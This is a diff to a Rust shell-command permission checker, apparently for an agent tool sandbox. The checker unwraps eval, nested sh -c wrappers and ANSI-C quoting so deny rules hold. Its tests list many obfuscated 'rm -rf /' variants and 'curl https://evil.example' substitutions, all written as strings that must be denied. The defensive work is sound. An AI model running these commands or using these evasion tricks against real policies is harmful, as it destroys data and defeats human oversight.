+        // macOS case-insensitive `/bin/RM -rf /` cannot bypass `rm -rf*` deny rules.
+        let first = argv.first()?;
+        let base = std::path::Path::new(first)
+            .file_name()
+            .and_then(|s| s.to_str())?
+            .to_ascii_lowercase();
+        if base != *first {
+            let mut base_argv = Vec::with_capacity(argv.len());
+            base_argv.push(base);
+            base_argv.extend(argv.iter().skip(1).cloned());
+            let base_norm = base_argv.join(" ");
+            return self.deny.matched_rule(&base_argv, &base_norm);
+        }
+        None
+    }
+
+    fn check_deny_and_unwrap(
+        &self,
+        raw: &str,
+        parsed: &ParsedShellCommand,
+        depth: usize,
+    ) -> Option<String> {
+        if !self.deny.is_empty() {
+            if let Some(rule) = self.deny.matches_raw_text(raw) {
+                return Some(format!(
+                    "shell command `{raw}` denied by permissions.commands.deny rule `{rule}`"
+                ));
+            }
+            for cmd in &parsed.simple_commands {
+                if let Some(rule) = self.match_deny_argv(&cmd.argv) {
+                    return Some(format!(
+                        "shell command `{raw}` denied by permissions.commands.deny rule `{rule}`"
+                    ));
+                }
+            }
+        }
+        if !self.deny.is_empty() || !self.allow.is_empty() {
+            if parsed.has_ambiguous_ansi_c {
+                return Some(format!(
+                    "shell command `{raw}` rejected: dialect-ambiguous ANSI-C `$'...'` escape"
+                ));
+            }
+            for cmd in &parsed.simple_commands {
+                let refs: Vec<&str> = cmd.argv.iter().map(String::as_str).collect();
+                match unwrap_posix_shell_argv(&refs) {
+                    PosixShellUnwrap::NotShell { prog_idx } => {
+                        let effective = cmd.argv.get(prog_idx..).unwrap_or(&[]);
+                        if prog_idx > 0 && !self.deny.is_empty() {
+                            if let Some(rule) = self.match_deny_argv(effective) {
+                                return Some(format!(
+                                    "shell command `{raw}` denied by permissions.commands.deny rule `{rule}`"
+                                ));
+                            }
+                        }
+                        // Unwrap `eval` arguments under active policies so `eval "r""m -rf /"`,
+                        // `eval - "r""m -rf /"`, and syntax-error partial-execution payloads
+                        // cannot evade `permissions.commands.deny`.
+                        if effective.first().map(String::as_str) == Some("eval") {
+                            if cmd.has_ansi_c_words {
+                                return Some(format!(
+                                    "shell command `{raw}` rejected: ANSI-C `$'...'` quoting in `eval` argument"
+                                ));
+                            }
+                            let mut eval_args = effective.get(1..).unwrap_or(&[]);
+                            while let Some(first) = eval_args.first().map(String::as_str) {
+                                if first == "--" || first == "-" {
+                                    eval_args = eval_args.get(1..).unwrap_or(&[]);
+                                } else if first.starts_with('-') {
+                                    return Some(format!(
+                                        "shell command `{raw}` rejected: unsupported flag `{first}` on `eval`"
+                                    ));
+                                } else {
+                                    break;
+                                }
+                            }
+                            let joined = eval_args.join(" ");
+                            let eval_trimmed = joined.trim();
+                            if !eval_trimmed.is_empty() {
+                                if !self.deny.is_empty() {
+                                    if let Some(rule) = self.deny.matches_raw_text(eval_trimmed) {
+                                        return Some(format!(
+                                            "shell command `{raw}` denied by permissions.commands.deny rule `{rule}`"
+                                        ));
+                                    }
+                                }
+                                if depth >= MAX_SHELL_UNWRAP_DEPTH {
+                                    return Some(format!(
+                                        "shell command `{raw}` rejected: exceeds maximum shell `eval` nesting depth"
+                                    ));
+                                }
+                                let eval_parsed = match parse_shell_command(eval_trimmed) {
+                                    Ok(p) => p,
+                                    Err(err) => {
+                                        return Some(format!(
+                                            "shell command `{raw}` rejected: nested `eval` script invalid: {err}"
+                                        ));
+                                    }
+                                };
+                                if let Some(reason) = self.check_deny_and_unwrap(
+                                    eval_trimmed,
+                                    &eval_parsed,
+                                    depth + 1,
+                                ) {
+                                    return Some(reason);
+                                }
+                            }
+                        }
+                    }
+                    PosixShellUnwrap::Refused => {
+                        return Some(format!(
+                            "shell command `{raw}` rejected: unrecognized or unsafe POSIX shell wrapper"
+                        ));
+                    }
+                    PosixShellUnwrap::Script {
+                        script: inner,
+                        strict_posix,
+                        ..
+                    } => {
+                        if cmd.has_ansi_c_words {
+                            return Some(format!(
+                                "shell command `{raw}` rejected: ANSI-C `$'...'` quoting in POSIX shell `-c` wrapper"
+                            ));
+                        }
+                        if depth >= MAX_SHELL_UNWRAP_DEPTH {
+                            return Some(format!(
+                                "shell command `{raw}` rejected: exceeds maximum shell `-c` nesting depth"
+                            ));
+                        }
+                        let inner_trimmed = inner.trim();
+                        let inner_parsed = match parse_shell_command(inner_trimmed) {
+                            Ok(p) => p,
+                            Err(err) => {
+                                if let Some(rule) = self.deny.matches_raw_text(inner_trimmed) {
+                                    return Some(format!(
+                                        "shell command `{raw}` denied by permissions.commands.deny rule `{rule}`"
+                                    ));
+                                }
+                                return Some(format!(
+                                    "shell command `{raw}` rejected: nested shell script invalid: {err}"
+                                ));
+                            }
+                        };
+                        if strict_posix && inner_parsed.has_any_ansi_c {
+                            return Some(format!(
+                                "shell command `{raw}` rejected: ANSI-C `$'...'` inside strict POSIX shell `-c` script"
+                            ));
+                        }
+                        if let Some(reason) =
+                            self.check_deny_and_unwrap(inner_trimmed, &inner_parsed, depth + 1)
+                        {
+                            return Some(reason);
+                        }
+                    }
+                }
+            }
+        }
+        None
     }
 }
 
@@ -1020,6 +1738,8 @@ mod tests {
             "cargo test \"${x:+$(curl https://evil.example)}\"",
             "cargo test ${a[0]}",
             "cargo test $((1 + 1))",
+            "cargo test $'\\nrm -rf /'",
+            "$\"cargo test\"",
         ] {
             assert!(
                 matches!(policy.evaluate(bypass), CommandPolicyVerdict::Deny(_)),
@@ -1056,10 +1776,99 @@ mod tests {
             "[[ $(curl https://evil.example) == 1 ]]; echo ok",
             "case x in $(curl https://evil.example)) echo ok ;; esac",
             "for ((i=$(curl https://evil.example); i<1; i++)); do echo ok; done",
+            "true && /bin/sh -c 'rm -rf /'",
+            "FOO=1 /bin/bash -c 'rm -rf /'",
+            "/bin/bash -c \"sh -c 'rm -rf /'\"",
+            "/bin/bash -c -e 'rm -rf /'",
+            "/bin/bash +e -c 'rm -rf /'",
+            "/bin/bash -oo errexit pipefail -c 'rm -rf /'",
+            "/usr/bin/env env bash -c 'rm -rf /'",
+            "/usr/bin/env -- X=1 /bin/bash -c 'rm -rf /'",
+            "/usr/bin/env -- X=1 rm -rf /",
+            "env rm -rf /",
+            "/bin/rm -rf /",
+            "/bin/SH -c 'rm -rf /'",
+            "/bin/BASH -c 'rm -rf /'",
+            "/usr/bin/ENV /bin/bash -c 'rm -rf /'",
+            "/bin/zsh -opipefail -c 'rm -rf /'",
+            "/bin/zsh -c -opipefail 'rm -rf /' 'cargo test'",
+            "/bin/sh -c 'eval \"$1\"' sh 'rm -rf /'",
+            "/bin/sh -c 'eval \"$0\"' 'rm -rf /'",
+            "/bin/sh -c 'eval \"$0\"' 'rm -rf ~ #/sh'",
+            "$'\\x72\\x6d' -rf /",
+            "/bin/bash -c $'rm\\x20-rf\\x20/'",
+            "/bin/bash -c $'cargo test\\nrm -rf /'",
+            "/bin/zsh -c $'echo ok\\C-Jrm -rf /'",
+            "/bin/zsh -c $'echo ok\\c;rm -rf /'",
+            "/bin/bash -c $'\\x{72}\\x{6d} -rf /'",
+            "/bin/ksh -c $'\\x072\\x06d -rf /'",
+            "/bin/bash -c $'echo ok\\c\\\\;rm -rf /'",
+            "/bin/bash -c $'echo ok\\u0000;rm -rf /'",
+            "/bin/bash -c $'echo ok\\U00000000;rm -rf /'",
+            "/bin/bash -c $'echo ok \\u0023;rm -rf /'",
+            "/bin/bash -c $'echo \\u0027;rm -rf /;echo \\u0027'",
+            "/bin/bash -c \"/bin/bash -c \\$'echo \\u0027x; r\\\"\\\"m -rf /; \\u0027'\"",
+            "/bin/sh -c $'echo ok \\x23;rm -rf /'",
+            "/bin/sh -c $'echo ok \\043;rm -rf /'",
+            "/bin/zsh -c \"eval \\$'true\\0;r\\\"\\\"m -rf /'\"",
+            "eval \"r\"\"m -rf /\"",
+            "eval \"true\\nr\\\"\\\"m -rf /\\n(\"",
+            "eval '() { r\"\"m -rf /; }'",
+            "eval - \"r\"\"m -rf /\"",
+            "eval - - \"r\"\"m -rf /\"",
+            "eval -- - \"r\"\"m -rf /\"",
+            "builtin eval \"r\"\"m -rf /\"",
+            "command eval \"r\"\"m -rf /\"",
+            "command /bin/bash -c \"r\"\"m -rf /\"",
+            "exec /bin/bash -c \"r\"\"m -rf /\"",
+            "nohup /bin/bash -c \"r\"\"m -rf /\"",
+            "command rm -rf /",
+            "exec rm -rf /",
+            "nohup rm -rf /",
+            "rm$'\\0'x -rf /",
+            "$'rm\\0'x -rf /",
+            "/bin/sh$'\\0'x -c 'rm -rf /'",
+            "echo $'\\'; rm -rf / #'",
+            "/bin/sh -c \"echo \\$'x\\\\' ; r\\\"\\\"m -rf / ; #'\"",
+            "/bin/dash -c \"echo \\$'ok'\"",
+            "echo > $'x\\'; r\"\"m -rf /; #'",
+            "echo $'\\400b'",
         ] {
             assert!(
                 matches!(policy.evaluate(blocked), CommandPolicyVerdict::Deny(_)),
                 "expected denylist to catch `{blocked}`"
+            );
+        }
+
+        // Standalone `$'\0'` (no trailing text after NUL), `command -v`, and valid `eval`
+        // variable assignments must remain allowed even with active deny rules.
+        for allowed_under_deny in [
+            "find . -print0 | while IFS= read -r -d $'\\0' f; do echo \"$f\"; done",
+            "/bin/bash -c \"find . -print0 | while IFS= read -r -d \\$'\\0' f; do echo \\\"\\$f\\\"; done\"",
+            "command -v rm",
+            "command -V curl",
+            "eval \"FOO=1\"",
+            "eval \"$(brew shellenv)\"",
+        ] {
+            assert_eq!(
+                policy.evaluate(allowed_under_deny),
+                CommandPolicyVerdict::Allow,
+                "deny-only policy must keep benign idiom allowed: `{allowed_under_deny}`"
+            );
+        }
+
+        // Default empty policy must keep standard `$'\0'` and `\x00` idioms allowed.
+        let default_policy = CompiledCommandPolicy::compile(&[], &[]).unwrap();
+        for ok_cmd in [
+            "find . -print0 | while IFS= read -r -d $'\\0' f; do echo \"$f\"; done",
+            "printf %s $'\\x00'",
+            "echo $'abc\\0def'",
+            "/bin/sh -c $'echo ok'",
+        ] {
+            assert_eq!(
+                default_policy.evaluate(ok_cmd),
+                CommandPolicyVerdict::Allow,
+                "default empty policy must allow `{ok_cmd}`"
             );
         }
     }
